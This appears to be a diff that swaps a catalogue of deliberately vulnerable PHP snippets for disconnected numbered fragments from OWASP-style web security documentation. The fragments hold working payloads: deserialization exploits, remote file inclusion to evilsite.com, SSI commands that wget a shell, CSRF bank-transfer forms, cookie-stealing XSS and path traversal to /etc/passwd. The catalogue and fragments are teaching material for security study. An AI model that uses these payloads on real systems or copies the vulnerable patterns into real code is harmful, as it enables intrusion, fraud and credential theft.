@@ -1,1070 +1,2400 @@
+// 1 -
+class Example1
+{
+   public $cache_file;
 
-1.  **Basic SQLi**
-    ```php
-    <?php
-    $id = $_GET['id'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    $result = mysqli_query($conn, "SELECT * FROM users WHERE id = " . $id);
-    // Vulnerable: Direct concatenation of user input
-    ?>
-    ```
-2.  **SQLi with INSERT**
-    ```php
-    <?php
-    $name = $_POST['name'];
-    $email = $_POST['email'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    mysqli_query($conn, "INSERT INTO users (name, email) VALUES ('$name', '$email')");
-    // Vulnerable: Variables directly in string
-    ?>
-    ```
-3.  **SQLi in UPDATE**
-    ```php
-    <?php
-    $id = $_POST['id'];
-    $new_password = $_POST['password'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    mysqli_query($conn, "UPDATE users SET password = '$new_password' WHERE id = $id");
-    // Vulnerable: Both variables are unsanitized
-    ?>
-    ```
-4.  **SQLi in DELETE**
-    ```php
-    <?php
-    $username = $_GET['username'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    mysqli_query($conn, "DELETE FROM users WHERE username = '$username'");
-    // Vulnerable: Unsanitized username
-    ?>
-    ```
-5.  **SQLi in ORDER BY**
-    ```php
-    <?php
-    $sortBy = $_GET['sort'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    $result = mysqli_query($conn, "SELECT * FROM products ORDER BY " . $sortBy);
-    // Vulnerable: User controls ORDER BY clause
-    ?>
-    ```
-6.  **SQLi in LIKE clause**
-    ```php
-    <?php
-    $search = $_GET['q'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    $result = mysqli_query($conn, "SELECT * FROM articles WHERE title LIKE '%$search%'");
-    // Vulnerable: Search term not escaped
-    ?>
-    ```
-7.  **SQLi using `REQUEST` superglobal**
-    ```php
-    <?php
-    $itemId = $_REQUEST['item_id'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    $result = mysqli_query($conn, "SELECT * FROM items WHERE item_id = $itemId");
-    // Vulnerable: Using $_REQUEST which can be GET or POST
-    ?>
-    ```
-8.  **SQLi with integer casting (bypassed if not strict)**
-    ```php
-    <?php
-    $userId = $_GET['user_id']; // e.g., "1 OR 1=1"
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    $result = mysqli_query($conn, "SELECT * FROM logs WHERE user_id = " . (int)$userId);
-    // Potentially vulnerable if casting is not strictly enforced or type juggling occurs before a different vulnerable query
-    ?>
-    ```
-9.  **Blind SQLi (Time-based)**
-    ```php
-    <?php
-    $id = $_GET['id'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    mysqli_query($conn, "SELECT * FROM products WHERE id = $id AND SLEEP(5)");
-    // Vulnerable: Can be used to infer data based on response time
-    ?>
-    ```
-10. **Second-Order SQLi (Stored SQLi)**
-    ```php
-    <?php
-    // First request: Store malicious input
-    $username = $_POST['username']; // e.g., "admin' --"
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    mysqli_query($conn, "UPDATE users SET last_login_ip = '$username' WHERE id = 1");
+   function __construct()
+   {
+      // some PHP code...
+   }
 
-    // Second request: Vulnerable query uses the stored malicious data
-    $details = mysqli_query($conn, "SELECT * FROM audit_log WHERE ip_address = (SELECT last_login_ip FROM users WHERE id = 1)");
-    // Vulnerable: The data retrieved from DB is used unsafely
-    ?>
-    ```
+   function __destruct()
+   {
+      $file = "/var/www/cache/tmp/{$this->cache_file}";
+      if (file_exists($file)) @unlink($file);
+   }
+}
 
----
+// some PHP code...
 
-## Cross-Site Scripting (XSS)
+$user_data = unserialize($_GET['data']);
 
-XSS vulnerabilities allow attackers to inject client-side scripts into web pages viewed by other users.
+// some PHP code...
 
-11. **Reflected XSS (Basic)**
-    ```php
-    <?php
-    $name = $_GET['name'];
-    echo "<h1>Welcome, " . $name . "!</h1>";
-    // Vulnerable: User input directly echoed
-    ?>
-    ```
-12. **Reflected XSS in HTML attribute**
-    ```php
-    <?php
-    $imgSrc = $_GET['image'];
-    echo "<img src='" . $imgSrc . "'>";
-    // Vulnerable: Input used in an attribute
-    ?>
-    ```
-13. **Reflected XSS in JavaScript**
-    ```php
-    <?php
-    $searchTerm = $_GET['query'];
-    echo "<script>var searchQuery = '$searchTerm'; console.log(searchQuery);</script>";
-    // Vulnerable: Input directly into JS block
-    ?>
-    ```
-14. **Stored XSS (Basic)**
-    ```php
-    <?php
-    // Storing data
-    if (isset($_POST['comment'])) {
-        $comment = $_POST['comment']; // e.g., <script>alert('XSS')</script>
-        file_put_contents("comments.txt", $comment . "\n", FILE_APPEND);
+
+// 2 -
+http://testsite.com/vuln.php?data=O:8:"Example1":1:{s:10:"cache_file";s:15:"../../index.php";}
+
+
+// 3 -
+class Example2
+{
+   private $hook;
+
+   function __construct()
+   {
+      // some PHP code...
+   }
+
+   function __wakeup()
+   {
+      if (isset($this->hook)) eval($this->hook);
+   }
+}
+
+// some PHP code...
+
+$user_data = unserialize($_COOKIE['data']);
+
+// some PHP code...
+
+
+// 4 -
+GET /vuln.php HTTP/1.0
+Host: testsite.com
+Cookie: data=O%3A8%3A%22Example2%22%3A1%3A%7Bs%3A14%3A%22%00Example2%00hook%22%3Bs%3A10%3A%22phpinfo%28%29%3B%22%3B%7D
+Connection: close
+
+
+// 5 -
+class Example2
+{
+   private $hook = "phpinfo();";
+}
+
+print urlencode(serialize(new Example2));
+
+
+// 6 -
+class Example3
+{
+   protected $obj;
+
+   function __construct()
+   {
+      // some PHP code...
+   }
+
+   function __toString()
+   {
+      if (isset($this->obj)) return $this->obj->getValue();
+   }
+}
+
+// some PHP code...
+
+$user_data = unserialize($_POST['data']);
+
+// some PHP code...
+
+
+// 7 -
+class SQL_Row_Value
+{
+   private $_table;
+
+   // some PHP code...
+
+   function getValue($id)
+   {
+      $sql = "SELECT * FROM {$this->_table} WHERE id = " . (int)$id;
+      $result = mysql_query($sql, $DBFactory::getConnection());
+      $row = mysql_fetch_assoc($result);
+
+      return $row['value'];
+   }
+}
+
+
+// 8 -
+class SQL_Row_Value
+{
+   private $_table = "SQL Injection";
+}
+
+class Example3
+{
+   protected $obj;
+
+   function __construct()
+   {
+      $this->obj = new SQL_Row_Value;
+   }
+}
+
+print urlencode(serialize(new Example3));
+
+
+// 9 -
+http://testsite.com/index.php?page=contact.php
+
+// 10 -
+http://testsite.com/?page=http://evilsite.com/evilcode.php
+
+// 11 -
+$myvar = "varname";
+$x = $_GET['arg'];
+eval("$myvar = $x;");
+
+
+// 12 -
+/index.php?arg=1; phpinfo()
+
+// 13 -
+/index.php?arg=1; system('id')
+
+// 14 -
+<?php
+
+$action = $_GET['action'];
+
+$action();
+
+?>
+
+
+// 15 -
+<?php
+
+$action = $_GET['action'];
+$pageid = $_GET['pageid'];
+
+$action($pageid);
+
+?>
+
+
+// 16 -
+<?php
+
+$action = $_GET['action'];
+
+call_user_func($action);
+?>
+
+
+// 17 -
+<?php
+
+$action = $_GET['action'];
+$pageid = $_GET['pageid'];
+
+call_user_func($action,$pageid);
+
+?>
+
+
+// 18 -
+<!--#exec cmd="cd /root/dir/">
+
+// 19 -
+<!--#exec cmd="wget http://mysite.com/shell.txt | rename shell.txt shell.php" -->
+
+// 20 -
+<!--#exec cmd="dir" -->
+
+// 21 -
+<!--#exec cmd="cd C:\admin\dir">
+
+// 22 -
+<!--#config errmsg="File not found, informs users and password"-->
+
+// 23 -
+<!--#echo var="DOCUMENT_NAME" -->
+
+// 24 -
+<!--#echo var="DOCUMENT_URI" -->
+
+// 25 -
+<!--#config timefmt="A %B %d %Y %r"-->
+
+// 26 -
+<!--#fsize file="ssi.shtml" -->
+
+// 27 -
+<!--#include file=”UUUUUUUU...UU”-->
+
+// 28 -
+www.vulnerablesite.org/index.asp?page=news.asp
+
+// 29 -
+www.vulnerablesite.org/index.asp?page=www.malicioussite.com/ssi_over.shtml
+
+// 30 -
+<script>...</script>
+
+// 31 -
+<body onload=alert('test1')>
+
+// 32 -
+onmouseover
+
+// 33 -
+<b onmouseover=alert('Wufff!')>click me!</b>
+
+// 34 -
+<img src="http://url.to.file.which/not.exist" onerror=alert(document.cookie);>
+
+// 35 -
+<IMG SRC=j&#X41vascript:alert('test2')>
+
+// 36 -
+<META HTTP-EQUIV="refresh"
+CONTENT="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgndGVzdDMnKTwvc2NyaXB0Pg">
+
+
+// 37 -
+<% String eid = request.getParameter("eid"); %>
+...
+Employee ID: <%= eid %>
+
+
+// 38 -
+<%...
+ Statement stmt = conn.createStatement();
+ ResultSet rs = stmt.executeQuery("select * from emp where id="+eid);
+ if (rs != null) {
+  rs.next();
+  String name = rs.getString("name");
+%>
+
+Employee Name: <%= name %>
+
+
+// 39 -
+<SCRIPT type="text/javascript">
+var adr = '../evil.php?cakemonster=' + escape(document.cookie);
+</SCRIPT>
+
+
+// 40 -
+<html>
+<body>
+<?php
+print "Not found: " . urldecode($_SERVER["REQUEST_URI"]);
+?>
+
+</body>
+</html>
+
+
+// 41 -
+http://testsite.test/file_which_not_exist
+
+// 42 -
+Not found: /file_which_not_exist
+
+// 43 -
+http://testsite.test/<script>alert("TEST");</script>
+
+// 44 -
+Not found: / (but with JavaScript code <script>alert("TEST");</script>)
+
+// 45 -
+GET http://bank.com/transfer.do?acct=BOB&amount=100 HTTP/1.1
+
+// 46 -
+http://bank.com/transfer.do?acct=MARIA&amount=100000
+
+// 47 -
+<a href="http://bank.com/transfer.do?acct=MARIA&amount=100000">View my Pictures!</a>
+
+// 48 -
+<img src="http://bank.com/transfer.do?acct=MARIA&amount=100000" width="0" height="0" border="0">
+
+// 49 -
+POST http://bank.com/transfer.do HTTP/1.1
+
+acct=BOB&amount=100
+
+
+// 50 -
+<form action="http://bank.com/transfer.do" method="POST">
+
+<input type="hidden" name="acct" value="MARIA"/>
+<input type="hidden" name="amount" value="100000"/>
+<input type="submit" value="View my pictures"/>
+
+</form>
+
+
+// 51 -
+<body onload="document.forms[0].submit()">
+
+<form...
+
+
+// 52 -
+PUT http://bank.com/transfer.do HTTP/1.1
+
+{ "acct":"BOB", "amount":100 }
+
+
+// 53 -
+<script>
+function put() {
+    var x = new XMLHttpRequest();
+    x.open("PUT","http://bank.com/transfer.do",true);
+    x.setRequestHeader("Content-Type", "application/json");
+    x.send(JSON.stringify({"acct":"BOB", "amount":100})); 
+}
+</script>
+
+<body onload="put()">
+
+
+// 54 -
+Access-Control-Allow-Origin: *
+
+// 55 -
+XMLHttpRequest
+
+// 56 -
+https://www.example.com/uptime.php?pin=https://www.example2.com/packx1/cs.jpg?&cmd=uname%20-a
+
+// 57 -
+<%
+If not isEmpty(Request( "Data" ) ) Then
+Dim fso, f
+'User input Data is written to a file named data.txt
+Set fso = CreateObject("Scripting.FileSystemObject")
+Set f = fso.OpenTextFile(Server.MapPath( "data.txt" ), 8, True)
+f.Write Request("Data") & vbCrLf
+f.close
+Set f = nothing
+Set fso = Nothing
+
+'Data.txt is executed
+Server.Execute( "data.txt" )
+
+Else
+%>
+
+<form>
+<input name="Data" /><input type="submit" name="Enter Data" />
+
+</form>
+<%
+End If
+%>)))
+
+
+// 58 -
+Warning: session_start() [function.session-start]: The session id contains illegal characters,
+valid characters are a-z, A-Z, 0-9 and '-,' in /home/example/public_html/includes/functions.php on line 2
+
+
+// 59 -
+<?php
+   echo file_get_contents(getcwd().$_GET['page']);
+?>
+
+
+// 60 -
+http://example.org/index.php?page=../../../../../../../home/example/public_html/includes/config.php
+
+// 61 -
+<?php
+   //Hidden configuration file containing database credentials.
+   $hostname = 'localhost';
+   $username = 'root';
+   $password = 'owasp_fpd';
+   $database = 'example_site';
+   $connector = mysql_connect($hostname, $username, $password);
+   mysql_select_db($database, $connector);
+?>
+
+
+// 62 -
+Warning: session_start() [function.session-start]: The session id contains illegal characters,
+valid characters are a-z, A-Z, 0-9 and '-,' in /home/alice/public_html/includes/functions.php on line 2
+
+
+// 63 -
+Warning: session_start() [function.session-start]: The session id contains illegal characters,
+valid characters are a-z, A-Z, 0-9 and '-,' in C:\Users\bob\public_html\includes\functions.php on line 2
+
+
+// 64 -
+http://example.org/index.php?page=about
+
+
+// 65 -
+http://example.org/index.php?page[]=about
+
+
+// 66 -
+Warning: opendir(Array): failed to open dir: No such file or directory in /home/omg/htdocs/index.php on line 84
+Warning: pg_num_rows(): supplied argument ... in /usr/home/example/html/pie/index.php on line 131
+
+
+// 67 -
+javascript:void(document.cookie="PHPSESSID=");
+
+
+// 68 -
+Warning: session_start() [function.session-start]: The session id contains illegal characters,
+valid characters are a-z, A-Z, 0-9 and '-,' in /home/example/public_html/includes/functions.php on line 2
+
+
+// 69 -
+error_reporting(0);
+
+
+// 70 -
+javascript:void(document.cookie='PHPSESSID=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA');
+
+
+// 71 -
+javascript:void(document.cookie='PHPSESSID=.');
+
+
+// 72 -
+Warning: session_start(): The session id is too long or contains illegal characters,
+valid characters are a-z, A-Z, 0-9 and '-,' in /home/example/public_html/includes/functions.php on line 2
+
+
+// 73 -
+<br />
+<b>Fatal error</b>:  Class 'SpellChecker' not found in <b>/home/victim/public_html/mambo/mambots/editors/mostlyce/jscripts/tiny_mce/plugins/spellchecker/classes/PSpellShell.php</b> on line <b>9</b><br />
+
+
+// 74 -
+http://vulnerable_host/preview.php?file=example.html
+
+// 75 -
+http://vulnerable_host/preview.php?file=../../../../etc/passwd
+
+// 76 -
+root:x:0:0:root:/root:/bin/bash
+bin:x:1:1:bin:/bin:/sbin/nologin
+daemon:x:2:2:daemon:/sbin:/sbin/nologin
+alex:x:500:500:alex:/home/alex:/bin/bash
+margo:x:501:501::/home/margo:/bin/bash
+...
+
+
+// 77 -
+<?php include($_GET['file'].".php"); ?>
+
+
+// 78 -
+null character
+
+// 79 -
+null terminator
+
+// 80 -
+http://vulnerable_host/preview.php?file=../../../../etc/passwd%00
+
+// 81 -
+php://filter/convert.base64-encode/resource=FILE
+
+// 82 -
+zip:///filename_path#internal_filename
+
+// 83 -
+filename_path
+
+// 84 -
+internal_filename
+
+// 85 -
+<?php phpinfo(); ?>
+
+// 86 -
+../avatar/target.jpg
+
+// 87 -
+zip://../avatar/target.jpg%23code
+
+// 88 -
+http://vulnerable_host/preview.php?file=zip://../avatar/target.jpg%23code
+
+// 89 -
+data://text/plain;base64,BASE64_STR
+
+// 90 -
+allow_url_include
+
+// 91 -
+<?php phpinfo(); ?>
+
+// 92 -
+PD9waHAgcGhwaW5mbygpOyA/Pg==
+
+// 93 -
+data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==
+
+// 94 -
+expect://command
+
+// 1 -
+Root directory:  “ / “ 
+Directory separator: “ / “
+
+
+// 2 -
+Root directory: “  <partition letter> : \ “
+Directory separator: “ / “ or “ \ ” 
+Note that windows allows filenames to be followed by extra . \ / characters.
+
+
+// 3 -
+?file=secret.doc%00.pdf
+
+// 4 -
+http://some_site.com.br/get-files.jsp?file=report.pdf
+http://some_site.com.br/get-page.php?home=aaa.html 
+http://some_site.com.br/some-page.asp?page=index.html
+
+
+// 5 -
+http://some_site.com.br/get-files?file=../../../../some dir/some file
+http://some_site.com.br/../../../../some dir/some file
+
+
+// 6 -
+http://some_site.com.br/../../../../etc/shadow
+http://some_site.com.br/get-files?file=/etc/passwd
+
+
+// 7 -
+http://some_site.com.br/some-page?page=http://other-site.com.br/other-page.htm/malicius-code.php
+
+// 8 -
+http://vulnerable-page.org/cgi-bin/main.cgi?file=main.cgi
+
+// 9 -
+<?php
+$template = 'blue.php';
+if ( is_set( $_COOKIE['TEMPLATE'] ) )
+   $template = $_COOKIE['TEMPLATE'];
+include ( "/home/users/phpguru/templates/" . $template );
+?>
+
+
+// 10 -
+GET /vulnerable.php HTTP/1.0
+Cookie: TEMPLATE=../../../../../../../../../etc/passwd
+
+
+// 11 -
+HTTP/1.0 200 OK
+Content-Type: text/html
+Server: Apache
+
+root:fi3sED95ibqR6:0:1:System Operator:/:/bin/ksh
+daemon:*:1:1::/tmp:
+phpguru:f8fk3j1OIf31.:182:100:Developer:/home/users/phpguru/:/bin/csh
+
+
+// 12 -
+/home/users/phpguru/templates/
+
+// 13 -
+http://testsite.com/get.php?f=list
+http://testsite.com/get.cgi?f=2
+http://testsite.com/get.asp?f=test
+
+
+// 14 -
+http://testsite.com/get.php?f=/var/www/html/get.php
+http://testsite.com/get.cgi?f=/var/www/html/admin/get.inc
+http://testsite.com/get.asp?f=/etc/passwd
+
+
+// 15 -
+security-and-quality
+
+// 16 -
+Files Changed
+
+// 17 -
+...
+String val = request.getParameter("val");
+try {
+    int value = Integer.parseInt(val);
+}
+catch (NumberFormatException) {
+    log.info("Failed to parse val = " + val);
+}
+...
+
+
+// 18 -
+INFO: Failed to parse val=twenty-one
+
+
+// 19 -
+INFO: Failed to parse val=twenty-one
+
+INFO: User logged out=badguy
+
+
+// 20 -
+https://www.somedomain.tld/index.php?file=`
+<?php echo phpinfo(); ?>`
+
+
+// 21 -
+<session-config>
+  <cookie-config>
+  <secure>`true`</secure>
+  </cookie-config>
+</session-config>
+
+
+// 22 -
+JSESSIONID
+
+// 23 -
+JSESSIONID
+
+// 24 -
+String sessionid = request.getSession().getId();
+
+// 25 -
+response.setHeader("SET-COOKIE", "JSESSIONID=" + sessionid + "; secure");
+
+// 26 -
+<httpCookies requireSSL="true" />
+
+// 27 -
+requireSSL="true"
+
+// 28 -
+<authentication mode="Forms">
+  <forms loginUrl="member_login.aspx"
+         cookieless="UseCookies"
+         `requireSSL="true"`
+         path="/MyApplication" />
+</authentication>
+
+
+// 29 -
+Global.asax.cs
+
+// 30 -
+protected void Application_EndRequest(Object sender, EventArgs e) {
+    // Iterate through any cookies found in the Response object.
+    foreach (string cookieName in Response.Cookies.AllKeys) {
+        Response.Cookies[cookieName]?.Secure = true;
     }
-    // Displaying data
-    $comments = file_get_contents("comments.txt");
-    echo nl2br($comments);
-    // Vulnerable: Stored input displayed without sanitization
-    ?>
-    ```
-15. **Stored XSS in database**
-    ```php
-    <?php
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    if (isset($_POST['profile_bio'])) {
-        $bio = $_POST['profile_bio'];
-        mysqli_query($conn, "UPDATE users SET bio = '$bio' WHERE id = 1"); // Storing
+} 
+
+
+// 31 -
+session.cookie_secure = True
+
+// 32 -
+void session_set_cookie_params ( int $lifetime  [, string $path  [, string $domain  
+                                  [, bool $secure= false  [, bool $httponly= false  ]]]] )
+
+
+// 33 -
+bool setcookie ( string $name  [, string $value  [, int $expire= 0  [, string $path  
+                 [, string $domain  [, bool $secure= false  [, bool $httponly= false  ]]]]]] )
+
+
+// 34 -
+CookieSecureTLS
+
+// 35 -
+app := iris.New()
+sess := sessions.New(sessions.Config{
+  CookieSecureTLS: true,
+  // ...more options
+})
+app.Use(sess.Handler())
+
+
+// 36 -
+app.Post("/", func(ctx iris.Context) {
+  ctx.SetCookie(&http.Cookie{
+    Secure: true,
+    // ...more options
+  })
+})
+
+
+// 37 -
+CookieSecure
+
+// 38 -
+ctx.SetCookieKV("name", "value", iris.CookieSecure)
+
+
+// 39 -
+app := iris.New()
+app.Use(withCookieOptions)
+
+withCookieOptions := func(ctx iris.Context) {
+	ctx.AddCookieOptions(iris.CookieSecure)
+	ctx.Next()
+}
+
+
+// 40 -
+Cookie.Secure
+
+// 41 -
+authConfig := auth.Configuration{
+  Cookie: auth.CookieConfiguration{
+    Secure: true,
+    // ...more options
+  },
+  // ...more options
+}
+
+
+// 42 -
+X-Powered-By
+
+// 43 -
+$ nc 127.0.0.1 80
+HEAD / HTTP/1.0
+
+HTTP/1.1 200 OK
+Server: nginx/1.0.14
+[...]
+X-Powered-By: Mono
+
+
+// 44 -
+X-Powered-By
+
+// 45 -
+X-Powered-By
+
+// 46 -
+X-Powered-By
+
+// 47 -
+HTTP/1.1 200 OK
+Server: nginx/1.0.14
+Date: Sat, 07 Sep 2013 08:19:15 GMT
+Content-Type: text/html;charset=ISO-8859-1
+Connection: close
+Vary: Accept-Encoding
+X-Powered-By: Blood, sweat and tears
+
+
+// 48 -
+X-Powered-By
+
+// 49 -
+X-Generator
+
+// 50 -
+HTTP/1.1 200 OK
+Server: nginx/1.4.1
+Date: Sat, 07 Sep 2013 09:22:52 GMT
+Content-Type: text/html
+Connection: keep-alive
+Vary: Accept-Encoding
+X-Powered-By: PHP/5.4.16-1~dotdeb.1
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate, post-check=0, pre-check=0
+Pragma: no-cache
+X-Generator: Swiftlet
+
+
+// 51 -
+/**
+* The name of CakePHP's session cookie.
+*
+* Note the guidelines for Session names states: "The session name references
+* the session id in cookies and URLs. It should contain only alphanumeric
+* characters."
+* @link http://php.net/session_name
+*/
+Configure::write('Session.cookie', 'CAKEPHP');
+
+
+// 52 -
+X-Powered-By
+
+// 53 -
+/wp-includes/
+
+// 54 -
+wp-login.php
+
+// 55 -
+https://wiki.owasp.org/index.php?title=Fingerprint_Web_Application_Framework&action=edit&section=4
+
+
+// 56 -
+functions.php
+
+// 57 -
+<meta name="generator" content="WordPress 3.9.2" />
+
+// 58 -
+<body id="phpbb"
+
+// 59 -
+<meta name="generator" content="MediaWiki 1.21.9" />
+
+// 60 -
+<meta name="generator" content="Joomla! - Open Source Content Management" />
+
+// 61 -
+<meta name="Generator" content="Drupal 7 (http://drupal.org)" />
+
+// 62 -
+DNN Platform - [http://www.dnnsoftware.com](http://www.dnnsoftware.com)
+
+// 63 -
+%framework_name%
+
+// 64 -
+<!-- START headerTags.cfm
+
+// 65 -
+ndxz-studio
+
+// 66 -
+https://vulnerablehost.com/managment_console
+
+// 67 -
+<?php if (!$loggedin) {
+     print "<script>window.location = '/login';</script>\n\n"; 
+} ?>
+<h1>Admin</h1>
+<a href=/mu>Manage Users</a><br />
+<a href=/ud>Update Database Settings</a>
+
+
+// 68 -
+<script>alert(123)</script>
+
+// 69 -
+"><script>alert(document.cookie)</script>
+
+// 70 -
+Welcome %username%
+
+// 71 -
+https://example.com/index.php?user=<script>alert(123)</script>
+
+
+// 72 -
+https://example.com/index.php?user=<script>window.onload = function() {var AllLinks=document.getElementsByTagName("a");AllLinks[0].href = "https://badexample.com/malicious.exe";}</script>
+
+
+// 73 -
+malicious.exe
+
+// 74 -
+<input type="text" name="state" value="INPUT_FROM_USER">
+
+
+// 75 -
+" onfocus="alert(document.cookie)
+
+
+// 76 -
+"><script >alert(document.cookie)</script >
+
+// 77 -
+"><ScRiPt>alert(document.cookie)</ScRiPt>
+
+// 78 -
+"%3cscript%3ealert(document.cookie)%3c/script%3e
+
+// 79 -
+<scr<script>ipt>alert(document.cookie)</script>
+
+
+// 80 -
+<?
+    $re = "/<script[^>]+src/i";
+
+    if (preg_match($re, $_GET['var']))
+    {
+        echo "Filtered";
+        return;
     }
-    $result = mysqli_query($conn, "SELECT bio FROM users WHERE id = 1");
-    $userData = mysqli_fetch_assoc($result);
-    echo "<div>" . $userData['bio'] . "</div>"; // Displaying
-    // Vulnerable: Data from DB echoed raw
-    ?>
-    ```
-16. **DOM-based XSS (PHP sets initial JS variable)**
-    ```php
-    <?php
-    $defaultTab = $_GET['tab'];
-    ?>
-    <script>
-        var initialTab = '<?php echo $defaultTab; ?>';
-        document.getElementById(initialTab).style.display = 'block'; // If initialTab contains JS
-    </script>
-    ```
-17. **XSS via `$_SERVER['PHP_SELF']`**
-    ```php
-    <form method="post" action="<?php echo $_SERVER['PHP_SELF']; ?>">
-        <input type="text" name="test">
-        <input type="submit">
-    </form>
-    <?php // Vulnerable if URL is crafted: /index.php/"><script>alert(1)</script> ?>
-    ```
-18. **XSS in `<a>` href attribute**
-    ```php
-    <?php
-    $website = $_GET['url'];
-    echo "<a href='" . $website . "'>Visit Site</a>";
-    // Vulnerable to javascript:alert(1)
-    ?>
-    ```
-19. **XSS via `echo` shorthand**
-    ```php
-    <?php $username = $_GET['user']; ?>
-    <p>User: <?= $username ?></p>
-    <?php // Vulnerable if short_open_tag is on and input is malicious ?>
-    ```
-20. **XSS in `json_encode` without `JSON_HEX_TAG` etc.**
-    ```php
-    <?php
-    $data = ['name' => $_GET['name']]; // e.g. <script>alert(1)</script>
-    ?>
-    <script>
-        var userData = <?php echo json_encode($data); ?>; // Vulnerable if not properly handled in JS
-        document.write(userData.name);
-    </script>
-    ```
+    echo "Welcome ".$_GET['var']." !";
+?>
 
----
 
-## Command Injection
+// 81 -
+<script src="https://attacker/xss.js"></script>
 
-Command Injection vulnerabilities allow attackers to execute arbitrary commands on the host operating system.
+// 82 -
+https://example/?var=<SCRIPT%20a=">"%20SRC="https://attacker/xss.js"></SCRIPT>
 
-21. **Basic Command Injection using `exec()`**
-    ```php
-    <?php
-    $filename = $_GET['file'];
-    exec("cat " . $filename, $output);
-    print_r($output);
-    // Vulnerable: User input directly in command
-    ?>
-    ```
-22. **Command Injection using `system()`**
-    ```php
-    <?php
-    $ip = $_GET['ip'];
-    system("ping -c 1 " . $ip);
-    // Vulnerable: User controls part of the command
-    ?>
-    ```
-23. **Command Injection using `passthru()`**
-    ```php
-    <?php
-    $command = $_GET['cmd'];
-    passthru("ls " . $command);
-    // Vulnerable: User supplies part of the ls command
-    ?>
-    ```
-24. **Command Injection using backticks**
-    ```php
-    <?php
-    $dir = $_GET['directory'];
-    $output = `ls -la $dir`;
-    echo "<pre>$output</pre>";
-    // Vulnerable: Backticks execute shell commands
-    ?>
-    ```
-25. **Command Injection with `shell_exec()`**
-    ```php
-    <?php
-    $host = $_GET['host'];
-    echo shell_exec("nslookup " . $host);
-    // Vulnerable: Unsanitized input to nslookup
-    ?>
-    ```
-26. **Command Injection in file operations (e.g., filename)**
-    ```php
-    <?php
-    $fileName = $_GET['filename']; // e.g., ";id"
-    $fileContent = "test";
-    file_put_contents($fileName, $fileContent);
-    // Potentially vulnerable on some systems if used later with a shell command
-    // More direct:
-    $cmd = "touch " . $_GET['newfile']; // e.g., "myevilfile;reboot"
-    exec($cmd);
-    ?>
-    ```
-27. **Command Injection through `popen()`**
-    ```php
-    <?php
-    $scriptName = $_GET['script'];
-    $handle = popen("/usr/bin/perl " . $scriptName, "r");
-    // Vulnerable if $scriptName can inject shell metacharacters
-    ?>
-    ```
-28. **Command Injection with `proc_open()`**
-    ```php
-    <?php
-    $target = $_GET['target'];
-    $descriptorspec = [0 => ["pipe", "r"], 1 => ["pipe", "w"]];
-    $process = proc_open("traceroute " . $target, $descriptorspec, $pipes);
-    // Vulnerable: $target concatenated into command
-    ?>
-    ```
-29. **Blind Command Injection**
-    ```php
-    <?php
-    $address = $_GET['address'];
-    exec("wget " . $address . " -O /dev/null"); // Output not shown, but command executes
-    // Vulnerable: Attacker can use out-of-band methods (e.g., HTTP request to their server)
-    ?>
-    ```
-30. **Command Injection after filtering (bypassing weak filter)**
-    ```php
-    <?php
-    $cmdArg = str_replace(";", "", $_GET['arg']); // Simple filter
-    exec("some_command " . $cmdArg); // Vulnerable if other metacharacters like `|` or `&&` are used
-    ?>
-    ```
 
----
+// 83 -
+https://example/
 
-## File Inclusion (LFI/RFI)
+// 84 -
+https://example/page.php?param=<script>[...]</script>
 
-File Inclusion vulnerabilities allow an attacker to include a local or remote file, potentially leading to code execution or information disclosure.
 
-31. **Local File Inclusion (LFI)**
-    ```php
-    <?php
-    $page = $_GET['page'];
-    include($page . ".php");
-    // Vulnerable: include('..%2F..%2Fetc%2Fpasswd')
-    ?>
-    ```
-32. **LFI with `include_once`**
-    ```php
-    <?php
-    $module = $_GET['module'];
-    include_once("modules/" . $module . "/init.php");
-    // Vulnerable: Path traversal can go outside 'modules'
-    ?>
-    ```
-33. **LFI with `require`**
-    ```php
-    <?php
-    $config = $_GET['config_file'];
-    require($config);
-    // Vulnerable: Arbitrary file inclusion
-    ?>
-    ```
-34. **LFI with `require_once`**
-    ```php
-    <?php
-    $className = $_GET['class'];
-    require_once($className . ".class.php");
-    // Vulnerable: User controls filename part
-    ?>
-    ```
-35. **Remote File Inclusion (RFI) - (requires `allow_url_include=On`)**
-    ```php
-    <?php
-    $library = $_GET['lib'];
-    include($library);
-    // Vulnerable if $library can be [http://attacker.com/shell.txt](http://attacker.com/shell.txt)
-    ?>
-    ```
-36. **LFI via `fopen()` and `fread()` then `eval()`**
-    ```php
-    <?php
-    $fileToRead = $_GET['file'];
-    $fh = fopen($fileToRead, 'r');
-    $code = fread($fh, filesize($fileToRead));
-    fclose($fh);
-    eval($code); // Dangerous combination
-    // Vulnerable: Reads and executes arbitrary file content
-    ?>
-    ```
-37. **LFI with null byte bypass (older PHP versions)**
-    ```php
-    <?php
-    $template = $_GET['template']; // e.g., ../../../etc/passwd%00
-    include($template . ".html.php");
-    // Vulnerable in PHP < 5.3.4
-    ?>
-    ```
-38. **LFI through `file_get_contents()` and `echo` (Info Disclosure)**
-    ```php
-    <?php
-    $logFile = $_GET['log'];
-    echo file_get_contents($logFile);
-    // Vulnerable: Can read arbitrary files
-    ?>
-    ```
-39. **LFI in `highlight_file()` (Info Disclosure)**
-    ```php
-    <?php
-    $scriptToShow = $_GET['script_path'];
-    highlight_file($scriptToShow);
-    // Vulnerable: Shows source code of arbitrary files
-    ?>
-    ```
-40. **LFI via `show_source()` (Alias of `highlight_file`)**
-    ```php
-    <?php
-    $sourceFile = $_GET['source'];
-    show_source($sourceFile);
-    // Vulnerable: Shows source code
-    ?>
-    ```
+// 85 -
+https://example/page.php?param=<script&param=>[...]</&param=script>
 
----
 
